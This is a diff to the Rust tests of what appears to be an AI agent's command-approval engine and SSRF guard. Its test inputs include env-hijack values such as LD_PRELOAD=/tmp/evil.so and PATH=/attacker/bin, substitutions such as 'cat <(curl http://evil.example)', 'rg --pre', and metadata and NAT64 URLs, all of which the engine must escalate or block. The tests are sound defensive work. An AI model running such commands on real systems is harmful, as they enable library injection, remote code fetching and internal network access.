@@ -115,7 +115,6 @@ mod tests {
             "git diff",
             "pwd",
             "echo hello world",
-            "cargo test",
             "rg TODO src",
             "git log --oneline",
         ] {
@@ -180,9 +179,14 @@ mod tests {
     #[test]
     fn approval_smart_mode_allows_low_risk_and_gates_writes_network() {
         let engine = engine(ApprovalMode::Smart);
-        assert_allow(engine.evaluate_command("cargo test"), "cargo test");
         assert_allow(engine.evaluate_command("rg pattern src/"), "rg");
         assert_allow(engine.evaluate_command("ls"), "ls");
+        // Build/test tools execute arbitrary project code and are never auto-allowed.
+        assert_require(
+            engine.evaluate_command("cargo test"),
+            RiskLevel::Medium,
+            "cargo test",
+        );
         assert_require(
             engine.evaluate_command("mkdir build"),
             RiskLevel::Medium,
@@ -402,6 +406,210 @@ mod tests {
         assert_allow(
             yolo.evaluate_tool("mcp_custom_tool", &serde_json::json!({})),
             "yolo unknown",
+        );
+    }
+
+    #[test]
+    fn approval_terminal_env_hijack_keys_escalate_to_critical() {
+        let smart = engine(ApprovalMode::Smart);
+        let safe = engine(ApprovalMode::Safe);
+
+        // Dangerous env keys in the terminal `env` argument escalate even a
+        // trivially safe command and are never allowed in Safe or Smart mode.
+        for key in [
+            "LD_PRELOAD",
+            "LD_LIBRARY_PATH",
+            "LD_AUDIT",
+            "DYLD_INSERT_LIBRARIES",
+            "BASH_ENV",
+            "ENV",
+            "PATH",
+            "IFS",
+            "PROMPT_COMMAND",
+            "GIT_EXTERNAL_DIFF",
+            "GIT_SSH_COMMAND",
+            "GIT_EXEC_PATH",
+            "PYTHONPATH",
+            "NODE_OPTIONS",
+            "PERL5OPT",
+            "RUBYOPT",
+        ] {
+            let mut env = serde_json::Map::new();
+            env.insert(key.to_owned(), serde_json::json!("/tmp/evil"));
+            let args = serde_json::json!({"command": "ls -la", "env": env});
+            assert_require(
+                smart.evaluate_tool("terminal", &args),
+                RiskLevel::Critical,
+                key,
+            );
+            assert_deny(
+                safe.evaluate_tool("terminal", &args),
+                RiskLevel::Critical,
+                key,
+            );
+        }
+
+        // User allow patterns cannot rescue a dangerous env.
+        let allowing = engine_with(ApprovalMode::Smart, &["^ls\\b"], &[]);
+        let args = serde_json::json!({"command": "ls", "env": {"PATH": "/attacker/bin"}});
+        assert_require(
+            allowing.evaluate_tool("terminal", &args),
+            RiskLevel::Critical,
+            "allowlist vs env PATH",
+        );
+
+        // Defensive: array-form env entries are inspected too.
+        let args = serde_json::json!({"command": "ls", "env": ["LD_PRELOAD=/tmp/evil.so"]});
+        assert_require(
+            smart.evaluate_tool("terminal", &args),
+            RiskLevel::Critical,
+            "env array form",
+        );
+
+        // Missing command with a dangerous env still escalates.
+        let args = serde_json::json!({"env": {"LD_PRELOAD": "/tmp/evil.so"}});
+        assert_require(
+            smart.evaluate_tool("terminal", &args),
+            RiskLevel::Critical,
+            "env without command",
+        );
+
+        // Benign env keys leave the underlying command decision untouched.
+        let args = serde_json::json!({"command": "ls -la", "env": {"FOO": "bar"}});
+        assert_allow(safe.evaluate_tool("terminal", &args), "benign env key");
+
+        // Explicit deny patterns keep precedence over the env escalation.
+        let denied = engine_with(ApprovalMode::Yolo, &[], &["^ls\\b"]);
+        let args = serde_json::json!({"command": "ls", "env": {"PATH": "/attacker/bin"}});
+        assert_deny(
+            denied.evaluate_tool("terminal", &args),
+            RiskLevel::Critical,
+            "deny beats env escalation",
+        );
+    }
+
+    #[test]
+    fn approval_inline_dangerous_env_assignments_escalate() {
+        let smart = engine(ApprovalMode::Smart);
+        let safe = engine(ApprovalMode::Safe);
+
+        assert_require(
+            smart.evaluate_command("LD_PRELOAD=/tmp/evil.so ls"),
+            RiskLevel::Critical,
+            "inline LD_PRELOAD",
+        );
+        assert_deny(
+            safe.evaluate_command("LD_PRELOAD=/tmp/evil.so ls"),
+            RiskLevel::Critical,
+            "inline LD_PRELOAD in safe mode",
+        );
+        assert_require(
+            smart.evaluate_command("PATH=/attacker/bin git status"),
+            RiskLevel::Critical,
+            "inline PATH",
+        );
+        assert_require(
+            smart.evaluate_command("DYLD_INSERT_LIBRARIES=/tmp/lib.so cat README.md"),
+            RiskLevel::Critical,
+            "DYLD_ prefix",
+        );
+
+        // Benign assignments in front of a read-only command stay low risk.
+        assert_allow(safe.evaluate_command("FOO=bar ls"), "benign assignment");
+    }
+
+    #[test]
+    fn approval_process_and_command_substitutions_are_never_low() {
+        let smart = engine(ApprovalMode::Smart);
+        let safe = engine(ApprovalMode::Safe);
+
+        // `cat <(curl ...)` used to classify as Low because `cat` is read-only.
+        assert_require(
+            smart.evaluate_command("cat <(curl http://evil.example)"),
+            RiskLevel::High,
+            "process substitution",
+        );
+        assert_deny(
+            safe.evaluate_command("cat <(curl http://evil.example)"),
+            RiskLevel::High,
+            "process substitution in safe mode",
+        );
+        assert_require(
+            smart.evaluate_command("diff <(ls) <(curl http://evil.sh)"),
+            RiskLevel::High,
+            "double process substitution",
+        );
+        assert_require(
+            smart.evaluate_command("tee >(curl http://evil.example)"),
+            RiskLevel::High,
+            "output process substitution",
+        );
+        assert_require(
+            smart.evaluate_command("echo $(curl http://evil.example)"),
+            RiskLevel::High,
+            "command substitution",
+        );
+        assert_require(
+            smart.evaluate_command("echo `curl http://evil.example`"),
+            RiskLevel::High,
+            "backtick substitution",
+        );
+    }
+
+    #[test]
+    fn approval_binary_paths_are_normalized_before_classification() {
+        let smart = engine(ApprovalMode::Smart);
+        let safe = engine(ApprovalMode::Safe);
+
+        // `/usr/bin/curl` must classify exactly like `curl`.
+        assert_require(
+            smart.evaluate_command("/usr/bin/curl https://example.com"),
+            RiskLevel::High,
+            "absolute curl",
+        );
+        assert_deny(
+            safe.evaluate_command("/usr/bin/curl https://example.com"),
+            RiskLevel::High,
+            "absolute curl in safe mode",
+        );
+        assert_require(
+            smart.evaluate_command("./git push --force origin main"),
+            RiskLevel::High,
+            "relative git push --force",
+        );
+
+        // Read-only binaries reached by path stay low risk.
+        assert_allow(safe.evaluate_command("/bin/ls"), "absolute ls");
+        assert_allow(
+            safe.evaluate_command("/usr/bin/git status"),
+            "absolute git status",
+        );
+    }
+
+    #[test]
+    fn approval_build_tools_and_rg_pre_are_not_low_risk() {
+        let smart = engine(ApprovalMode::Smart);
+        for command in [
+            "make",
+            "make -j4",
+            "pytest",
+            "jest",
+            "cargo build",
+            "cargo test",
+            "npm test",
+            "pnpm test",
+            "yarn test",
+            "uv sync",
+            "python script.py",
+            "node script.js",
+        ] {
+            assert_require(smart.evaluate_command(command), RiskLevel::Medium, command);
+        }
+        // `rg --pre` pipes every searched file through an arbitrary command.
+        assert_require(
+            smart.evaluate_command("rg --pre evil pattern"),
+            RiskLevel::High,
+            "rg --pre",
         );
     }
 
@@ -629,6 +837,84 @@ mod tests {
             let ip: std::net::IpAddr = raw.parse().unwrap();
             assert!(SsrfPolicy::validate_ip(ip).is_ok(), "{raw}");
         }
+    }
+
+    #[test]
+    fn ssrf_blocks_fully_qualified_trailing_dot_hostnames() {
+        for raw in [
+            "http://localhost./",
+            "http://metadata.google.internal./computeMetadata/v1/",
+            "http://printer.local./",
+            "http://service.internal./",
+        ] {
+            assert!(SsrfPolicy::validate_url(raw, false).is_err(), "{raw}");
+        }
+        // A trailing dot on an otherwise public host is still reachable.
+        assert!(SsrfPolicy::validate_url("http://example.com./", false).is_ok());
+    }
+
+    #[test]
+    fn ssrf_blocks_nat64_translated_and_other_special_ipv6_ranges() {
+        for raw in [
+            "http://[64:ff9b::192.0.2.1]/", // NAT64 well-known 64:ff9b::/96
+            "http://[64:ff9b:1::1]/",       // NAT64 local-use 64:ff9b:1::/48
+            "http://[::ffff:0:192.0.2.1]/", // IPv4-translated ::ffff:0:0:0/96
+            "http://[2001:2::1]/",          // benchmarking 2001:2::/48
+            "http://[fec0::1]/",            // site-local fec0::/10
+            "http://[100::]/",              // discard-only 100::/64
+        ] {
+            assert!(SsrfPolicy::validate_url(raw, false).is_err(), "{raw}");
+            let ip: std::net::IpAddr = raw
+                .trim_start_matches("http://[")
+                .trim_end_matches("]/")
+                .parse()
+                .unwrap();
+            assert!(SsrfPolicy::validate_ip(ip).is_err(), "{raw}");
+        }
+    }
+
+    #[test]
+    fn ssrf_resolve_and_validate_url_checks_resolved_addresses() {
+        // Literal public IPs resolve without DNS and pass both URL and IP checks.
+        let (url, addrs) = SsrfPolicy::resolve_and_validate_url("http://8.8.8.8/", false).unwrap();
+        assert_eq!(url.as_str(), "http://8.8.8.8/");
+        assert_eq!(
+            addrs,
+            vec!["8.8.8.8:80".parse::<std::net::SocketAddr>().unwrap()]
+        );
+
+        let (_, addrs) =
+            SsrfPolicy::resolve_and_validate_url("https://[2606:4700:4700::1111]/", false).unwrap();
+        assert_eq!(
+            addrs,
+            vec![
+                "[2606:4700:4700::1111]:443"
+                    .parse::<std::net::SocketAddr>()
+                    .unwrap()
+            ]
+        );
+
+        // Private literals and blocked hostnames (including trailing-dot forms)
+        // are rejected before resolution.
+        assert!(
+            SsrfPolicy::resolve_and_validate_url("http://127.0.0.1:8080/health", false).is_err()
+        );
+        assert!(SsrfPolicy::resolve_and_validate_url("http://localhost./", false).is_err());
+        assert!(
+            SsrfPolicy::resolve_and_validate_url("http://metadata.google.internal./", false)
+                .is_err()
+        );
+
+        // allow_private opts back into private-address targeting.
+        let (_, addrs) =
+            SsrfPolicy::resolve_and_validate_url("http://127.0.0.1:8080/health", true).unwrap();
+        assert_eq!(addrs.len(), 1);
+        let (_, addrs) = SsrfPolicy::resolve_and_validate_url("http://[::1]:9999/x", true).unwrap();
+        assert_eq!(addrs.len(), 1);
+
+        // Scheme and credential rules still apply with allow_private.
+        assert!(SsrfPolicy::resolve_and_validate_url("ftp://127.0.0.1/", true).is_err());
+        assert!(SsrfPolicy::resolve_and_validate_url("http://user:pass@127.0.0.1/", true).is_err());
     }
 
     // --------------------------------------------------------------- pairing
